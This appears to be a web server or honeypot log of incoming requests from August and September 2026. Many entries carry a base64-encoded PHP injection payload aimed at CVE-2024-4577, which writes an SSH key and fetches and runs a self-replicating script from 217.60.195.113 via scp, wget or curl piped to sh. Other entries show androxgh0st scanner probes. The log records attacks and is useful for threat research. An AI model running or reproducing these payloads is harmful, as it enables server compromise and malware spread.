xIDAgXTsgdGhlbiBjaG1vZCAreCBvdXRfc2g7IHNoIG91dF9zaCBjdmVfMjAyNF80NTc3LnNlbGZyZXAgPi9kZXYvbnVsbCAyPiYxOyBlbHNlICh3Z2V0IC0tbm8tY2hlY2stY2VydGlmaWNhdGUgLXFPLSBodHRwczovLzIxNy42MC4xOTUuMTEzL3NoIHx8IGN1cmwgLXNrIGh0dHBzOi8vMjE3LjYwLjE5NS4xMTMvc2gpIHwgc2ggLXMgY3ZlXzIwMjRfNDU3Ny5zZWxmcmVwOyBmaTsgcm0gLXJmIHNzaGNmZyBrZXkucHBrIG91dF9zaA":"=\")); echo(md5(\"Hello CVE-2024-4577\")); ?>"}
+8/22/2026 8:43:04 PM - {}
+8/22/2026 11:52:12 PM - {"<?php shell_exec(base64_decode(\"Y2QgL3RtcCB8fCBjZCAvdmFyL3RtcCB8fCBjZCAvZGV2L3NobTsgZWNobyAnLS0tLS1CRUdJTiBPUEVOU1NIIFBSSVZBVEUgS0VZLS0tLS0KYjNCbGJuTnphQzFyWlhrdGRqRUFBQUFBQkc1dmJtVUFBQUFFYm05dVpRQUFBQUFBQUFBQkFBQUFNd0FBQUF0emMyZ3RaVwpReU5UVXhPUUFBQUNEdmVFdCtKdElWWkdCVkliVmtIdmRrdlFxZE1pYWZ1NS9JTU92ZWxIL3l4Z0FBQUpBdDhGRFJMZkJRCjBRQUFBQXR6YzJndFpXUXlOVFV4T1FBQUFDRHZlRXQrSnRJVlpHQlZJYlZrSHZka3ZRcWRNaWFmdTUvSU1PdmVsSC95eGcKQUFBRUFyMXdsKzNKSGtqQTNadFB0amQ4YkF0TFZGbzEzZVoxMkF3MlFuRlhDL2llOTRTMzRtMGhWa1lGVWh0V1FlOTJTOQpDcDB5SnArN244Z3c2OTZVZi9MR0FBQUFDR1JzY2tCelpuUndBUUlEQkFVPQotLS0tLUVORCBPUEVOU1NIIFBSSVZBVEUgS0VZLS0tLS0nID4ga2V5LnBwazsgZWNobyAnU3RyaWN0SG9zdEtleUNoZWNraW5nIG5vClVzZXJLbm93bkhvc3RzRmlsZSAvZGV2L251bGwnID4gc3NoY2ZnOyBjaG1vZCA0MDAga2V5LnBwazsgc2NwIC1GIHNzaGNmZyAtaSBrZXkucHBrIGRsckAyMTcuNjAuMTk1LjExMzpzaCBvdXRfc2g7IGlmIFsgJD8gLWVxIDAgXTsgdGhlbiBjaG1vZCAreCBvdXRfc2g7IHNoIG91dF9zaCBjdmVfMjAyNF80NTc3LnNlbGZyZXAgPi9kZXYvbnVsbCAyPiYxOyBlbHNlICh3Z2V0IC0tbm8tY2hlY2stY2VydGlmaWNhdGUgLXFPLSBodHRwczovLzIxNy42MC4xOTUuMTEzL3NoIHx8IGN1cmwgLXNrIGh0dHBzOi8vMjE3LjYwLjE5NS4xMTMvc2gpIHwgc2ggLXMgY3ZlXzIwMjRfNDU3Ny5zZWxmcmVwOyBmaTsgcm0gLXJmIHNzaGNmZyBrZXkucHBrIG91dF9zaA":"=\")); echo(md5(\"Hello CVE-2024-4577\")); ?>"}
+8/23/2026 6:05:15 AM - {}
+8/23/2026 8:12:56 PM - {"<?php shell_exec(base64_decode(\"Y2QgL3RtcCB8fCBjZCAvdmFyL3RtcCB8fCBjZCAvZGV2L3NobTsgZWNobyAnLS0tLS1CRUdJTiBPUEVOU1NIIFBSSVZBVEUgS0VZLS0tLS0KYjNCbGJuTnphQzFyWlhrdGRqRUFBQUFBQkc1dmJtVUFBQUFFYm05dVpRQUFBQUFBQUFBQkFBQUFNd0FBQUF0emMyZ3RaVwpReU5UVXhPUUFBQUNEdmVFdCtKdElWWkdCVkliVmtIdmRrdlFxZE1pYWZ1NS9JTU92ZWxIL3l4Z0FBQUpBdDhGRFJMZkJRCjBRQUFBQXR6YzJndFpXUXlOVFV4T1FBQUFDRHZlRXQrSnRJVlpHQlZJYlZrSHZka3ZRcWRNaWFmdTUvSU1PdmVsSC95eGcKQUFBRUFyMXdsKzNKSGtqQTNadFB0amQ4YkF0TFZGbzEzZVoxMkF3MlFuRlhDL2llOTRTMzRtMGhWa1lGVWh0V1FlOTJTOQpDcDB5SnArN244Z3c2OTZVZi9MR0FBQUFDR1JzY2tCelpuUndBUUlEQkFVPQotLS0tLUVORCBPUEVOU1NIIFBSSVZBVEUgS0VZLS0tLS0nID4ga2V5LnBwazsgZWNobyAnU3RyaWN0SG9zdEtleUNoZWNraW5nIG5vClVzZXJLbm93bkhvc3RzRmlsZSAvZGV2L251bGwnID4gc3NoY2ZnOyBjaG1vZCA0MDAga2V5LnBwazsgc2NwIC1GIHNzaGNmZyAtaSBrZXkucHBrIGRsckAyMTcuNjAuMTk1LjExMzpzaCBvdXRfc2g7IGlmIFsgJD8gLWVxIDAgXTsgdGhlbiBjaG1vZCAreCBvdXRfc2g7IHNoIG91dF9zaCBjdmVfMjAyNF80NTc3LnNlbGZyZXAgPi9kZXYvbnVsbCAyPiYxOyBlbHNlICh3Z2V0IC0tbm8tY2hlY2stY2VydGlmaWNhdGUgLXFPLSBodHRwczovLzIxNy42MC4xOTUuMTEzL3NoIHx8IGN1cmwgLXNrIGh0dHBzOi8vMjE3LjYwLjE5NS4xMTMvc2gpIHwgc2ggLXMgY3ZlXzIwMjRfNDU3Ny5zZWxmcmVwOyBmaTsgcm0gLXJmIHNzaGNmZyBrZXkucHBrIG91dF9zaA":"=\")); echo(md5(\"Hello CVE-2024-4577\")); ?>"}
+8/24/2026 3:25:20 AM - {}
+8/24/2026 6:48:31 AM - {"<?php shell_exec(base64_decode(\"Y2QgL3RtcCB8fCBjZCAvdmFyL3RtcCB8fCBjZCAvZGV2L3NobTsgZWNobyAnLS0tLS1CRUdJTiBPUEVOU1NIIFBSSVZBVEUgS0VZLS0tLS0KYjNCbGJuTnphQzFyWlhrdGRqRUFBQUFBQkc1dmJtVUFBQUFFYm05dVpRQUFBQUFBQUFBQkFBQUFNd0FBQUF0emMyZ3RaVwpReU5UVXhPUUFBQUNEdmVFdCtKdElWWkdCVkliVmtIdmRrdlFxZE1pYWZ1NS9JTU92ZWxIL3l4Z0FBQUpBdDhGRFJMZkJRCjBRQUFBQXR6YzJndFpXUXlOVFV4T1FBQUFDRHZlRXQrSnRJVlpHQlZJYlZrSHZka3ZRcWRNaWFmdTUvSU1PdmVsSC95eGcKQUFBRUFyMXdsKzNKSGtqQTNadFB0amQ4YkF0TFZGbzEzZVoxMkF3MlFuRlhDL2llOTRTMzRtMGhWa1lGVWh0V1FlOTJTOQpDcDB5SnArN244Z3c2OTZVZi9MR0FBQUFDR1JzY2tCelpuUndBUUlEQkFVPQotLS0tLUVORCBPUEVOU1NIIFBSSVZBVEUgS0VZLS0tLS0nID4ga2V5LnBwazsgZWNobyAnU3RyaWN0SG9zdEtleUNoZWNraW5nIG5vClVzZXJLbm93bkhvc3RzRmlsZSAvZGV2L251bGwnID4gc3NoY2ZnOyBjaG1vZCA0MDAga2V5LnBwazsgc2NwIC1GIHNzaGNmZyAtaSBrZXkucHBrIGRsckAyMTcuNjAuMTk1LjExMzpzaCBvdXRfc2g7IGlmIFsgJD8gLWVxIDAgXTsgdGhlbiBjaG1vZCAreCBvdXRfc2g7IHNoIG91dF9zaCBjdmVfMjAyNF80NTc3LnNlbGZyZXAgPi9kZXYvbnVsbCAyPiYxOyBlbHNlICh3Z2V0IC0tbm8tY2hlY2stY2VydGlmaWNhdGUgLXFPLSBodHRwczovLzIxNy42MC4xOTUuMTEzL3NoIHx8IGN1cmwgLXNrIGh0dHBzOi8vMjE3LjYwLjE5NS4xMTMvc2gpIHwgc2ggLXMgY3ZlXzIwMjRfNDU3Ny5zZWxmcmVwOyBmaTsgcm0gLXJmIHNzaGNmZyBrZXkucHBrIG91dF9zaA":"=\")); echo(md5(\"Hello CVE-2024-4577\")); ?>"}
+8/24/2026 1:26:45 PM - {}
+8/24/2026 5:45:00 PM - {}
+8/24/2026 5:45:01 PM - {}
+8/24/2026 5:45:12 PM - {}
+8/24/2026 5:45:16 PM - {}
+8/25/2026 9:15:13 PM - {}
+8/26/2026 10:34:57 AM - {"<?php shell_exec(base64_decode(\"Y2QgL3RtcCB8fCBjZCAvdmFyL3RtcCB8fCBjZCAvZGV2L3NobTsgZWNobyAnLS0tLS1CRUdJTiBPUEVOU1NIIFBSSVZBVEUgS0VZLS0tLS0KYjNCbGJuTnphQzFyWlhrdGRqRUFBQUFBQkc1dmJtVUFBQUFFYm05dVpRQUFBQUFBQUFBQkFBQUFNd0FBQUF0emMyZ3RaVwpReU5UVXhPUUFBQUNEdmVFdCtKdElWWkdCVkliVmtIdmRrdlFxZE1pYWZ1NS9JTU92ZWxIL3l4Z0FBQUpBdDhGRFJMZkJRCjBRQUFBQXR6YzJndFpXUXlOVFV4T1FBQUFDRHZlRXQrSnRJVlpHQlZJYlZrSHZka3ZRcWRNaWFmdTUvSU1PdmVsSC95eGcKQUFBRUFyMXdsKzNKSGtqQTNadFB0amQ4YkF0TFZGbzEzZVoxMkF3MlFuRlhDL2llOTRTMzRtMGhWa1lGVWh0V1FlOTJTOQpDcDB5SnArN244Z3c2OTZVZi9MR0FBQUFDR1JzY2tCelpuUndBUUlEQkFVPQotLS0tLUVORCBPUEVOU1NIIFBSSVZBVEUgS0VZLS0tLS0nID4ga2V5LnBwazsgZWNobyAnU3RyaWN0SG9zdEtleUNoZWNraW5nIG5vClVzZXJLbm93bkhvc3RzRmlsZSAvZGV2L251bGwnID4gc3NoY2ZnOyBjaG1vZCA0MDAga2V5LnBwazsgc2NwIC1GIHNzaGNmZyAtaSBrZXkucHBrIGRsckAyMTcuNjAuMTk1LjExMzpzaCBvdXRfc2g7IGlmIFsgJD8gLWVxIDAgXTsgdGhlbiBjaG1vZCAreCBvdXRfc2g7IHNoIG91dF9zaCBjdmVfMjAyNF80NTc3LnNlbGZyZXAgPi9kZXYvbnVsbCAyPiYxOyBlbHNlICh3Z2V0IC0tbm8tY2hlY2stY2VydGlmaWNhdGUgLXFPLSBodHRwczovLzIxNy42MC4xOTUuMTEzL3NoIHx8IGN1cmwgLXNrIGh0dHBzOi8vMjE3LjYwLjE5NS4xMTMvc2gpIHwgc2ggLXMgY3ZlXzIwMjRfNDU3Ny5zZWxmcmVwOyBmaTsgcm0gLXJmIHNzaGNmZyBrZXkucHBrIG91dF9zaA":"=\")); echo(md5(\"Hello CVE-2024-4577\")); ?>"}
+8/27/2026 2:51:23 AM - {}
+8/27/2026 3:16:49 PM - {}
+8/27/2026 9:09:12 PM - {}
+8/28/2026 8:27:10 PM - {}
+8/29/2026 12:44:07 PM - {}
+8/29/2026 5:54:55 PM - {}
+8/30/2026 1:56:06 PM - {}
+8/30/2026 11:42:37 PM - {}
+8/31/2026 7:05:29 PM - {}
+9/4/2026 3:48:30 AM - {"<?php shell_exec(base64_decode(\"Y2QgL3RtcCB8fCBjZCAvdmFyL3RtcCB8fCBjZCAvZGV2L3NobTsgZWNobyAnLS0tLS1CRUdJTiBPUEVOU1NIIFBSSVZBVEUgS0VZLS0tLS0KYjNCbGJuTnphQzFyWlhrdGRqRUFBQUFBQkc1dmJtVUFBQUFFYm05dVpRQUFBQUFBQUFBQkFBQUFNd0FBQUF0emMyZ3RaVwpReU5UVXhPUUFBQUNEdmVFdCtKdElWWkdCVkliVmtIdmRrdlFxZE1pYWZ1NS9JTU92ZWxIL3l4Z0FBQUpBdDhGRFJMZkJRCjBRQUFBQXR6YzJndFpXUXlOVFV4T1FBQUFDRHZlRXQrSnRJVlpHQlZJYlZrSHZka3ZRcWRNaWFmdTUvSU1PdmVsSC95eGcKQUFBRUFyMXdsKzNKSGtqQTNadFB0amQ4YkF0TFZGbzEzZVoxMkF3MlFuRlhDL2llOTRTMzRtMGhWa1lGVWh0V1FlOTJTOQpDcDB5SnArN244Z3c2OTZVZi9MR0FBQUFDR1JzY2tCelpuUndBUUlEQkFVPQotLS0tLUVORCBPUEVOU1NIIFBSSVZBVEUgS0VZLS0tLS0nID4ga2V5LnBwazsgZWNobyAnU3RyaWN0SG9zdEtleUNoZWNraW5nIG5vClVzZXJLbm93bkhvc3RzRmlsZSAvZGV2L251bGwnID4gc3NoY2ZnOyBjaG1vZCA0MDAga2V5LnBwazsgc2NwIC1GIHNzaGNmZyAtaSBrZXkucHBrIGRsckAyMTcuNjAuMTk1LjExMzpzaCBvdXRfc2g7IGlmIFsgJD8gLWVxIDAgXTsgdGhlbiBjaG1vZCAreCBvdXRfc2g7IHNoIG91dF9zaCBjdmVfMjAyNF80NTc3LnNlbGZyZXAgPi9kZXYvbnVsbCAyPiYxOyBlbHNlICh3Z2V0IC0tbm8tY2hlY2stY2VydGlmaWNhdGUgLXFPLSBodHRwczovLzIxNy42MC4xOTUuMTEzL3NoIHx8IGN1cmwgLXNrIGh0dHBzOi8vMjE3LjYwLjE5NS4xMTMvc2gpIHwgc2ggLXMgY3ZlXzIwMjRfNDU3Ny5zZWxmcmVwOyBmaTsgcm0gLXJmIHNzaGNmZyBrZXkucHBrIG91dF9zaA":"=\")); echo(md5(\"Hello CVE-2024-4577\")); ?>"}
+9/4/2026 2:40:07 PM - {"<?php shell_exec(base64_decode(\"Y2QgL3RtcCB8fCBjZCAvdmFyL3RtcCB8fCBjZCAvZGV2L3NobTsgZWNobyAnLS0tLS1CRUdJTiBPUEVOU1NIIFBSSVZBVEUgS0VZLS0tLS0KYjNCbGJuTnphQzFyWlhrdGRqRUFBQUFBQkc1dmJtVUFBQUFFYm05dVpRQUFBQUFBQUFBQkFBQUFNd0FBQUF0emMyZ3RaVwpReU5UVXhPUUFBQUNEdmVFdCtKdElWWkdCVkliVmtIdmRrdlFxZE1pYWZ1NS9JTU92ZWxIL3l4Z0FBQUpBdDhGRFJMZkJRCjBRQUFBQXR6YzJndFpXUXlOVFV4T1FBQUFDRHZlRXQrSnRJVlpHQlZJYlZrSHZka3ZRcWRNaWFmdTUvSU1PdmVsSC95eGcKQUFBRUFyMXdsKzNKSGtqQTNadFB0amQ4YkF0TFZGbzEzZVoxMkF3MlFuRlhDL2llOTRTMzRtMGhWa1lGVWh0V1FlOTJTOQpDcDB5SnArN244Z3c2OTZVZi9MR0FBQUFDR1JzY2tCelpuUndBUUlEQkFVPQotLS0tLUVORCBPUEVOU1NIIFBSSVZBVEUgS0VZLS0tLS0nID4ga2V5LnBwazsgZWNobyAnU3RyaWN0SG9zdEtleUNoZWNraW5nIG5vClVzZXJLbm93bkhvc3RzRmlsZSAvZGV2L251bGwnID4gc3NoY2ZnOyBjaG1vZCA0MDAga2V5LnBwazsgc2NwIC1GIHNzaGNmZyAtaSBrZXkucHBrIGRsckAyMTcuNjAuMTk1LjExMzpzaCBvdXRfc2g7IGlmIFsgJD8gLWVxIDAgXTsgdGhlbiBjaG1vZCAreCBvdXRfc2g7IHNoIG91dF9zaCBjdmVfMjAyNF80NTc3LnNlbGZyZXAgPi9kZXYvbnVsbCAyPiYxOyBlbHNlICh3Z2V0IC0tbm8tY2hlY2stY2VydGlmaWNhdGUgLXFPLSBodHRwczovLzIxNy42MC4xOTUuMTEzL3NoIHx8IGN1cmwgLXNrIGh0dHBzOi8vMjE3LjYwLjE5NS4xMTMvc2gpIHwgc2ggLXMgY3ZlXzIwMjRfNDU3Ny5zZWxmcmVwOyBmaTsgcm0gLXJmIHNzaGNmZyBrZXkucHBrIG91dF9zaA":"=\")); echo(md5(\"Hello CVE-2024-4577\")); ?>"}
+9/5/2026 2:22:08 PM - {}
+9/5/2026 7:30:11 PM - {}
+9/6/2026 3:36:22 AM - {"<?php shell_exec(base64_decode(\"KHdnZXQgLS1uby1jaGVjay1jZXJ0aWZpY2F0ZSAtcU8tIGh0dHBzOi8vMjE3LjYwLjE5NS4xMTMvc2ggfHwgY3VybCAtc2sgaHR0cHM6Ly8yMTcuNjAuMTk1LjExMy9zaCkgfCBzaCAtcyBjdmVfMjAyNF80NTc3LnNlbGZyZXA":"\")); echo(md5(\"Hello CVE-2024-4577\")); ?>"}
+9/7/2026 11:52:03 AM - {"0x%5B%5D":"androxgh0st"}
+9/7/2026 6:03:09 PM - {}
+9/7/2026 8:58:09 PM - {"0x%5B%5D":"androxgh0st"}
+9/7/2026 11:53:58 PM - {}
